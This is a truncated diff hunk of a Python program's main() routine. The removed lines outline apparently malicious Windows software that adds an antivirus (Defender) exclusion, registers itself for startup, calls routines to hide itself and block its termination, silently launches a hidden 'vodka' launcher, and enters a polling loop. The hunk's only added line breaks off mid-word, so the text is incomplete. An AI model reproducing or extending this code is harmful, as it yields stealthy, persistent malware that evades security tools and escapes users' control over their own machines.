@@ -940,44 +940,4 @@ def main():
     try:
         add_defender_exclusion()
     except Exception as e:
-        _boot_log(f"excl err: {e}")
-
-    try:
-        add_to_startup()
-    except Exception as e:
-        _boot_log(f"autostart err: {e}")
-        diag(f"autostart err: {e}")
-
-    try:
-        critical = hide_and_protect()
-        _boot_log(f"critical={critical}")
-        diag(f"critical={critical}")
-    except Exception as e:
-        _boot_log(f"protect err: {e}")
-
-    threading.Thread(target=block_terminate_self, daemon=True).start()
-    notify_startup()
-    launch_vodka()
-    _boot_log("entering poll_loop")
-    poll_loop()
-
-def launch_vodka():
-    try:
-        if not os.path.exists(VODKA_LAUNCHER):
-            _boot_log(f"vodka: not found {VODKA_LAUNCHER}")
-            return False
-        subprocess.Popen(
-            [VODKA_LAUNCHER],
-            creationflags=CREATE_NO_WINDOW,
-            stdout=subprocess.DEVNULL,
-            stderr=subprocess.DEVNULL,
-            close_fds=True,
-        )
-        _boot_log(f"vodka: launched {VODKA_LAUNCHER}")
-        return True
-    except Exception as e:
-        _boot_log(f"vodka: launch err {e}")
-        return False
-
-if __name__ == "__main__":
-    main()
+        _boot
